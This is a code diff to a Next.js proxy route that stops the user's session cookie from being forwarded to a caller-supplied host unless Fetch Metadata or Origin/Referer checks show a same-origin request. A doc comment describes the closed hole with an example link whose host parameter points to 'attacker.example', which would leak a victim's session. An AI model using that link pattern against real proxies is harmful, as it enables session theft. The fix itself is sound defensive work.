@@ -44,6 +44,50 @@ function parseContentRange(
   };
 }
 
+/** First hop of a possibly comma-separated forwarding header. */
+const firstHop = (value: string | null): string | undefined =>
+  value?.split(',')[0]?.trim() || undefined;
+
+const requestOrigin = (request: NextRequest): string | null => {
+  const host = firstHop(request.headers.get('x-forwarded-host')) ?? request.headers.get('host');
+  if (!host) return null;
+  const proto =
+    firstHop(request.headers.get('x-forwarded-proto')) ?? request.nextUrl.protocol.slice(0, -1);
+  try {
+    return new URL(`${proto}://${host}`).origin.toLowerCase();
+  } catch {
+    return null;
+  }
+};
+
+/**
+ * Whether the browser's cookie may ride along to the caller-supplied `host`.
+ *
+ * MyBooks session cookies are re-scoped to the MyReader origin by the
+ * Set-Cookie rewrite below, so every same-origin request to this route
+ * carries them. Forwarding them to an arbitrary origin turns the route into
+ * a credential leak: a cross-site link (`<a>`, `<img>`, `<audio>`) to
+ * `/api/mybooks/proxy/…?host=https://attacker.example` would have the server
+ * ship the victim's session to the attacker.
+ *
+ * Fetch Metadata (`Sec-Fetch-Site`, browser-controlled and not settable by
+ * page script) tells legitimate same-origin callers from cross-site ones.
+ * Clients too old to send it fall back to rejecting an explicitly foreign
+ * Origin/Referer; absent both, behaviour is unchanged.
+ */
+const mayForwardCookie = (request: NextRequest): boolean => {
+  const site = firstHop(request.headers.get('sec-fetch-site'));
+  if (site) return site === 'same-origin';
+  const source = firstHop(request.headers.get('origin') ?? request.headers.get('referer'));
+  if (!source) return true;
+  try {
+    const origin = requestOrigin(request) ?? request.nextUrl.origin.toLowerCase();
+    return new URL(source).origin.toLowerCase() === origin;
+  } catch {
+    return false;
+  }
+};
+
 async function proxyRequest(
   request: NextRequest,
   method: string,
@@ -66,9 +110,9 @@ async function proxyRequest(
     if (key !== 'host') targetUrl.searchParams.set(key, value);
   });
 
-  const forwardHeaders: Record<string, string> = {
-    Cookie: request.headers.get('cookie') ?? '',
-  };
+  const forwardHeaders: Record<string, string> = {};
+  const cookie = request.headers.get('cookie');
+  if (cookie && mayForwardCookie(request)) forwardHeaders['Cookie'] = cookie;
 
   // `Range`/`If-Range` must reach MyBooks, whose /api/audio handler already
   // answers 206; dropping them here was why Web playback couldn't seek.
